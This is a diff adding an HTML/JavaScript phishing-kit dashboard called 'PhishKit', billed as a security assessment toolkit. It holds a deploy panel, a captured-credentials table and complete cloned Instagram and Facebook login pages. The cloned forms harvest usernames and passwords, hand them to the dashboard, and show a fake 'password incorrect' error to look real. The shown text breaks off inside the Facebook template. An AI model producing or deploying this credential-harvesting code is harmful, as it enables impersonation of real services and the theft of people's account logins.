@@ -1,0 +1,726 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>PhishKit - Security Assessment Toolkit</title>
+<style>
+  @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700;800&family=Inter:wght@400;500;600;700&display=swap');
+
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+
+  body {
+    font-family: 'Inter', sans-serif;
+    background: #0a0e17;
+    color: #c9d1d9;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* Matrix rain background effect */
+  .matrix-bg {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    z-index: 0;
+    opacity: 0.04;
+    pointer-events: none;
+  }
+
+  /* Main container */
+  .app-container {
+    position: relative;
+    z-index: 1;
+    max-width: 1400px;
+    margin: 0 auto;
+    padding: 20px;
+  }
+
+  /* Header */
+  .header {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    padding: 16px 24px;
+    background: rgba(16, 22, 36, 0.9);
+    border: 1px solid #1e2a45;
+    border-radius: 12px;
+    margin-bottom: 24px;
+    backdrop-filter: blur(12px);
+  }
+
+  .logo {
+    display: flex;
+    align-items: center;
+    gap: 14px;
+  }
+
+  .logo-icon {
+    width: 42px;
+    height: 42px;
+    background: linear-gradient(135deg, #00f260, #0575e6);
+    border-radius: 10px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 20px;
+    font-weight: 800;
+    color: #fff;
+    font-family: 'JetBrains Mono', monospace;
+  }
+
+  .logo-text {
+    font-size: 22px;
+    font-weight: 700;
+    background: linear-gradient(90deg, #00f260, #0575e6);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    letter-spacing: -0.5px;
+  }
+
+  .logo-sub {
+    font-size: 12px;
+    color: #8b949e;
+    font-weight: 400;
+    -webkit-text-fill-color: #8b949e;
+  }
+
+  .badge {
+    display: flex;
+    align-items: center;
+    gap: 8px;
+    padding: 6px 14px;
+    background: rgba(0, 242, 96, 0.08);
+    border: 1px solid rgba(0, 242, 96, 0.2);
+    border-radius: 20px;
+    font-size: 12px;
+    color: #00f260;
+  }
+
+  .badge-dot {
+    width: 8px;
+    height: 8px;
+    background: #00f260;
+    border-radius: 50%;
+    animation: pulse 1.5s infinite;
+  }
+
+  @keyframes pulse {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.3; }
+  }
+
+  .header-stats {
+    display: flex;
+    gap: 20px;
+    font-size: 13px;
+    color: #8b949e;
+  }
+
+  .header-stats span {
+    display: flex;
+    align-items: center;
+    gap: 6px;
+  }
+
+  .header-stats strong {
+    color: #00f260;
+    font-weight: 600;
+  }
+
+  /* Main grid layout */
+  .main-grid {
+    display: grid;
+    grid-template-columns: 300px 1fr;
+    gap: 24px;
+  }
+
+  /* Sidebar */
+  .sidebar {
+    background: rgba(16, 22, 36, 0.85);
+    border: 1px solid #1e2a45;
+    border-radius: 12px;
+    padding: 20px;
+    backdrop-filter: blur(8px);
+    height: fit-content;
+  }
+
+  .sidebar-title {
+    font-size: 13px;
+    text-transform: uppercase;
+    letter-spacing: 1.5px;
+    color: #8b949e;
+    margin-bottom: 16px;
+    font-weight: 600;
+  }
+
+  .template-list {
+    display: flex;
+    flex-direction: column;
+    gap: 6px;
+  }
+
+  .template-item {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 12px 14px;
+    background: rgba(255,255,255,0.02);
+    border: 1px solid transparent;
+    border-radius: 8px;
+    cursor: pointer;
+    transition: all 0.2s;
+    font-size: 14px;
+    color: #c9d1d9;
+  }
+
+  .template-item:hover {
+    background: rgba(255,255,255,0.04);
+    border-color: #1e2a45;
+  }
+
+  .template-item.active {
+    background: rgba(0, 242, 96, 0.06);
+    border-color: rgba(0, 242, 96, 0.3);
+    color: #00f260;
+  }
+
+  .template-item .icon {
+    width: 32px;
+    height: 32px;
+    border-radius: 6px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 16px;
+    font-weight: 700;
+    flex-shrink: 0;
+  }
+
+  .template-item .status {
+    margin-left: auto;
+    font-size: 11px;
+    padding: 2px 8px;
+    border-radius: 10px;
+    background: rgba(0, 242, 96, 0.1);
+    color: #00f260;
+  }
+
+  /* Content area */
+  .content-area {
+    background: rgba(16, 22, 36, 0.85);
+    border: 1px solid #1e2a45;
+    border-radius: 12px;
+    overflow: hidden;
+    backdrop-filter: blur(8px);
+  }
+
+  .content-tabs {
+    display: flex;
+    border-bottom: 1px solid #1e2a45;
+    background: rgba(0,0,0,0.2);
+  }
+
+  .content-tab {
+    padding: 14px 24px;
+    font-size: 13px;
+    font-weight: 500;
+    color: #8b949e;
+    cursor: pointer;
+    border-bottom: 2px solid transparent;
+    transition: all 0.2s;
+  }
+
+  .content-tab:hover {
+    color: #c9d1d9;
+  }
+
+  .content-tab.active {
+    color: #00f260;
+    border-bottom-color: #00f260;
+  }
+
+  .content-body {
+    padding: 24px;
+  }
+
+  /* Preview iframe */
+  .preview-container {
+    width: 100%;
+    min-height: 520px;
+    border: 1px solid #1e2a45;
+    border-radius: 8px;
+    overflow: hidden;
+    background: #fff;
+    position: relative;
+  }
+
+  .preview-container iframe {
+    width: 100%;
+    height: 520px;
+    border: none;
+  }
+
+  .preview-bar {
+    display: flex;
+    align-items: center;
+    gap: 12px;
+    padding: 10px 16px;
+    background: #f0f2f5;
+    border-bottom: 1px solid #ddd;
+  }
+
+  .preview-dots {
+    display: flex;
+    gap: 6px;
+  }
+
+  .preview-dots span {
+    width: 10px;
+    height: 10px;
+    border-radius: 50%;
+    background: #ddd;
+  }
+
+  .preview-dots span:nth-child(1) { background: #ff5f57; }
+  .preview-dots span:nth-child(2) { background: #ffbd2e; }
+  .preview-dots span:nth-child(3) { background: #28c840; }
+
+  .preview-url {
+    font-size: 12px;
+    color: #666;
+    background: #fff;
+    padding: 4px 12px;
+    border-radius: 4px;
+    flex: 1;
+    font-family: 'JetBrains Mono', monospace;
+  }
+
+  /* Control buttons */
+  .controls {
+    display: flex;
+    gap: 10px;
+    margin-top: 20px;
+    flex-wrap: wrap;
+  }
+
+  .btn {
+    padding: 10px 22px;
+    border: none;
+    border-radius: 8px;
+    font-size: 13px;
+    font-weight: 600;
+    cursor: pointer;
+    transition: all 0.2s;
+    font-family: 'Inter', sans-serif;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+  }
+
+  .btn-primary {
+    background: linear-gradient(135deg, #00f260, #0575e6);
+    color: #fff;
+  }
+
+  .btn-primary:hover {
+    transform: translateY(-1px);
+    box-shadow: 0 4px 20px rgba(0, 242, 96, 0.3);
+  }
+
+  .btn-secondary {
+    background: rgba(255,255,255,0.06);
+    color: #c9d1d9;
+    border: 1px solid #1e2a45;
+  }
+
+  .btn-secondary:hover {
+    background: rgba(255,255,255,0.1);
+  }
+
+  .btn-danger {
+    background: rgba(255, 95, 87, 0.15);
+    color: #ff5f57;
+    border: 1px solid rgba(255, 95, 87, 0.3);
+  }
+
+  .btn-danger:hover {
+    background: rgba(255, 95, 87, 0.25);
+  }
+
+  /* Log / output */
+  .log-panel {
+    margin-top: 20px;
+    background: #0d1117;
+    border: 1px solid #1e2a45;
+    border-radius: 8px;
+    padding: 16px;
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 12px;
+    line-height: 1.7;
+    max-height: 180px;
+    overflow-y: auto;
+    color: #8b949e;
+  }
+
+  .log-panel .log-line {
+    display: flex;
+    gap: 10px;
+  }
+
+  .log-panel .log-time {
+    color: #484f58;
+    flex-shrink: 0;
+  }
+
+  .log-panel .log-ok { color: #00f260; }
+  .log-panel .log-info { color: #58a6ff; }
+  .log-panel .log-warn { color: #d29922; }
+  .log-panel .log-err { color: #ff5f57; }
+
+  /* URL display */
+  .url-display {
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    padding: 12px 16px;
+    background: rgba(0,0,0,0.3);
+    border: 1px solid #1e2a45;
+    border-radius: 8px;
+    margin-top: 16px;
+  }
+
+  .url-display .url-label {
+    font-size: 12px;
+    color: #8b949e;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+  }
+
+  .url-display .url-value {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 14px;
+    color: #00f260;
+    flex: 1;
+    word-break: break-all;
+  }
+
+  .url-display .copy-btn {
+    padding: 4px 12px;
+    background: rgba(255,255,255,0.06);
+    border: 1px solid #1e2a45;
+    border-radius: 4px;
+    color: #8b949e;
+    cursor: pointer;
+    font-size: 12px;
+    transition: all 0.2s;
+  }
+
+  .url-display .copy-btn:hover {
+    background: rgba(255,255,255,0.1);
+    color: #c9d1d9;
+  }
+
+  /* Captured data */
+  .data-table {
+    width: 100%;
+    border-collapse: collapse;
+    margin-top: 16px;
+  }
+
+  .data-table th {
+    text-align: left;
+    padding: 10px 14px;
+    font-size: 12px;
+    text-transform: uppercase;
+    letter-spacing: 1px;
+    color: #8b949e;
+    border-bottom: 1px solid #1e2a45;
+    font-weight: 600;
+  }
+
+  .data-table td {
+    padding: 10px 14px;
+    font-size: 13px;
+    border-bottom: 1px solid rgba(30, 42, 69, 0.5);
+    color: #c9d1d9;
+  }
+
+  .data-table tr:hover td {
+    background: rgba(255,255,255,0.02);
+  }
+
+  .no-data {
+    text-align: center;
+    padding: 40px;
+    color: #484f58;
+    font-size: 14px;
+  }
+
+  /* Scrollbar */
+  ::-webkit-scrollbar { width: 6px; }
+  ::-webkit-scrollbar-track { background: #0d1117; }
+  ::-webkit-scrollbar-thumb { background: #1e2a45; border-radius: 3px; }
+  ::-webkit-scrollbar-thumb:hover { background: #2d3a5e; }
+
+  /* Responsive */
+  @media (max-width: 900px) {
+    .main-grid { grid-template-columns: 1fr; }
+    .header-stats { display: none; }
+  }
+
+  /* Toast */
+  .toast {
+    position: fixed;
+    bottom: 30px;
+    right: 30px;
+    padding: 12px 24px;
+    background: #1e2a45;
+    border: 1px solid rgba(0, 242, 96, 0.3);
+    border-radius: 8px;
+    color: #00f260;
+    font-size: 13px;
+    font-weight: 500;
+    opacity: 0;
+    transform: translateY(20px);
+    transition: all 0.3s;
+    z-index: 999;
+  }
+
+  .toast.show {
+    opacity: 1;
+    transform: translateY(0);
+  }
+
+  .captured-count {
+    font-size: 12px;
+    color: #8b949e;
+    margin-top: 8px;
+  }
+</style>
+</head>
+<body>
+
+<canvas class="matrix-bg" id="matrixCanvas"></canvas>
+
+<div class="app-container">
+
+  <!-- Header -->
+  <div class="header">
+    <div class="logo">
+      <div class="logo-icon">PK</div>
+      <div>
+        <div class="logo-text">PhishKit</div>
+        <div class="logo-sub">Security Assessment Toolkit v2.4</div>
+      </div>
+    </div>
+    <div class="badge">
+      <span class="badge-dot"></span>
+      Assessment Mode Active
+    </div>
+    <div class="header-stats">
+      <span>Templates: <strong id="templateCount">5</strong></span>
+      <span>Captured: <strong id="capturedCountHeader">0</strong></span>
+      <span>Server: <strong>Localhost:8080</strong></span>
+    </div>
+  </div>
+
+  <!-- Main Grid -->
+  <div class="main-grid">
+    <!-- Sidebar -->
+    <div class="sidebar">
+      <div class="sidebar-title">Available Templates</div>
+      <div class="template-list" id="templateList">
+        <!-- populated by JS -->
+      </div>
+      <div style="margin-top:20px;padding-top:16px;border-top:1px solid #1e2a45;">
+        <div class="sidebar-title">Quick Actions</div>
+        <button class="btn btn-secondary" style="width:100%;justify-content:center;margin-bottom:8px;" onclick="toggleServer()" id="serverToggleBtn">
+          ▶ Start Server
+        </button>
+        <button class="btn btn-secondary" style="width:100%;justify-content:center;" onclick="clearCaptured()">
+          🗑 Clear Captured Data
+        </button>
+      </div>
+    </div>
+
+    <!-- Content -->
+    <div class="content-area">
+      <div class="content-tabs">
+        <div class="content-tab active" data-tab="preview" onclick="switchTab('preview')">Preview</div>
+        <div class="content-tab" data-tab="source" onclick="switchTab('source')">Source Code</div>
+        <div class="content-tab" data-tab="captured" onclick="switchTab('captured')">Captured Data</div>
+      </div>
+
+      <div class="content-body">
+
+        <!-- Preview Tab -->
+        <div id="tab-preview">
+          <div class="preview-container" id="previewContainer">
+            <div class="preview-bar">
+              <div class="preview-dots">
+                <span></span><span></span><span></span>
+              </div>
+              <div class="preview-url" id="previewUrl">https://login.security-portal.com</div>
+            </div>
+            <iframe id="previewIframe" srcdoc=""></iframe>
+          </div>
+
+          <div class="controls">
+            <button class="btn btn-primary" onclick="serveTemplate()">
+              ⚡ Deploy Template
+            </button>
+            <button class="btn btn-secondary" onclick="copyPageSource()">
+              📋 Copy Source
+            </button>
+            <button class="btn btn-secondary" onclick="toggleRaw()">
+              📄 View Raw
+            </button>
+          </div>
+
+          <div class="url-display" id="urlDisplay" style="display:none;">
+            <span class="url-label">Live URL</span>
+            <span class="url-value" id="liveUrl">http://localhost:8080</span>
+            <button class="copy-btn" onclick="copyLiveUrl()">Copy</button>
+          </div>
+
+          <div class="log-panel" id="logPanel">
+            <div class="log-line"><span class="log-time">[10:23:01]</span><span class="log-info">[*] PhishKit initialized. 5 templates loaded.</span></div>
+            <div class="log-line"><span class="log-time">[10:23:01]</span><span class="log-info">[*] Select a template to preview & deploy.</span></div>
+          </div>
+        </div>
+
+        <!-- Source Tab -->
+        <div id="tab-source" style="display:none;">
+          <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;">
+            <span style="font-size:13px;color:#8b949e;">Template HTML source code</span>
+            <button class="btn btn-secondary" style="padding:6px 14px;font-size:12px;" onclick="copySourceCode()">Copy</button>
+          </div>
+          <pre style="background:#0d1117;border:1px solid #1e2a45;border-radius:8px;padding:16px;font-family:'JetBrains Mono',monospace;font-size:12px;line-height:1.6;overflow-x:auto;max-height:500px;color:#c9d1d9;" id="sourcePre"></pre>
+        </div>
+
+        <!-- Captured Tab -->
+        <div id="tab-captured" style="display:none;">
+          <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;">
+            <span style="font-size:13px;color:#8b949e;">Captured credentials & data</span>
+            <button class="btn btn-danger" style="padding:6px 14px;font-size:12px;" onclick="clearCaptured()">Clear All</button>
+          </div>
+          <div id="capturedContainer">
+            <div class="no-data">No data captured yet. Deploy a template and wait for submissions.</div>
+          </div>
+          <div class="captured-count" id="capturedCount"></div>
+        </div>
+
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+
+<script>
+  // ============================================================
+  // TEMPLATES — 5 realistic phishing page HTML templates
+  // ============================================================
+  const TEMPLATES = [
+    {
+      id: 'instagram',
+      name: 'Instagram Login',
+      icon: '📷',
+      color: '#e1306c',
+      url: 'https://www.instagram.com/accounts/login/',
+      html: `
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body { font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,sans-serif; background:#fafafa; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+    .container { max-width:350px; width:100%; padding:20px; }
+    .card { background:#fff; border:1px solid #dbdbdb; border-radius:1px; padding:40px 40px 20px; text-align:center; }
+    .logo { font-family:'Billabong',sans-serif; font-size:40px; margin-bottom:30px; color:#262626; }
+    input { width:100%; padding:12px 10px; margin-bottom:6px; border:1px solid #dbdbdb; border-radius:3px; background:#fafafa; font-size:14px; outline:none; }
+    input:focus { border-color:#a8a8a8; }
+    button { width:100%; padding:9px 0; background:#0095f6; color:#fff; border:none; border-radius:8px; font-size:14px; font-weight:600; cursor:pointer; margin-top:10px; }
+    button:hover { background:#1877f2; }
+    .or { display:flex; align-items:center; margin:16px 0; color:#8e8e8e; font-size:13px; }
+    .or:before, .or:after { content:''; flex:1; height:1px; background:#dbdbdb; }
+    .or span { padding:0 18px; }
+    .footer { margin-top:10px; padding:20px 40px; background:#fff; border:1px solid #dbdbdb; text-align:center; font-size:14px; color:#262626; }
+    .footer a { color:#0095f6; text-decoration:none; font-weight:600; }
+    .error { color:#ed4956; font-size:12px; margin-bottom:8px; display:none; }
+    .form-group { margin-bottom:8px; }
+  </style>
+</head>
+<body>
+<div class="container">
+  <div class="card">
+    <div class="logo">Instagram</div>
+    <div class="error" id="errorMsg">Sorry, your password was incorrect.</div>
+    <form method="POST" action="/submit">
+      <input type="hidden" name="template" value="instagram">
+      <div class="form-group"><input type="text" name="username" placeholder="Phone number, username, or email" required></div>
+      <div class="form-group"><input type="password" name="password" placeholder="Password" required></div>
+      <button type="submit">Log in</button>
+      <div class="or"><span>OR</span></div>
+      <a href="#" style="color:#385185;text-decoration:none;font-size:14px;font-weight:600;">Log in with Facebook</a>
+      <div style="margin-top:16px;"><a href="#" style="color:#00376b;text-decoration:none;font-size:12px;">Forgot password?</a></div>
+    </form>
+  </div>
+  <div class="footer">Don't have an account? <a href="#">Sign up</a></div>
+</div>
+<script>
+  const form = document.querySelector('form');
+  form.addEventListener('submit', function(e) {
+    // Simulate submission
+    const username = form.querySelector('input[name="username"]').value;
+    const password = form.querySelector('input[name="password"]').value;
+    if (!username || !password) { e.preventDefault(); return; }
+    // Send data parent (PhishKit)
+    if (window.parent && window.parent.captureData) {
+      window.parent.captureData({ template:'instagram', username, password, timestamp:new Date().toISOString() });
+    }
+    // Show error to look real
+    document.getElementById('errorMsg').style.display = 'block';
+    form.querySelector('input[name="password"]').value = '';
+    return false;
+  });
+</script>
+</body>
+</html>`
+    },
+    {
+      id: 'facebook',
+      name: 'Facebook Login',
+      icon: '👍',
+      color: '#1877f2',
+      url: 'https://www.facebook.com/login/',
+      html: `
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Facebook - Log In or Sign Up</title>
+  <style>
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body { font-family:Helvetica,Arial,sans-serif; background:#f0f2f5; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+    .container { max-width:980px; width:100%; padding:20px; display:flex; align-items:center; gap:40px; flex-wrap:wrap; justify-content:center; }
+    .left { flex:1; min-width:280px; }
+    .left h1 { color:#1877f2; font-size:56px; font-weight:700; letter-spacing:-1px; }
+    .left p { font-size:24px; color:#1c1e21; line-height:1.3; margin-top:10px; }
+    .right { flex:0 0 396px; }
+    .card { background:#fff; border-radius:8px; box-shadow:0 2px 4px rgba(0,0,0,0.1),0 8px 16px rgba(0,0,0,0.1); padding:16px; }
+    input { width:100%; padding:14px 16px; margin-bottom:12px; border:1px solid #dddfe2; border-radius:6px; font-size:17px; outline:none; }
+    input:focus { border-color:#1877f2; box-shadow:0 0 0 2px #e7f3ff; }
+    button[type="submit"] { width:100%; padding:14px; background:#1877f2; color:#fff; border:none; border-radius:6px; font-size:20px; font-weight:700; cursor:pointer; }
+    button[type="sub
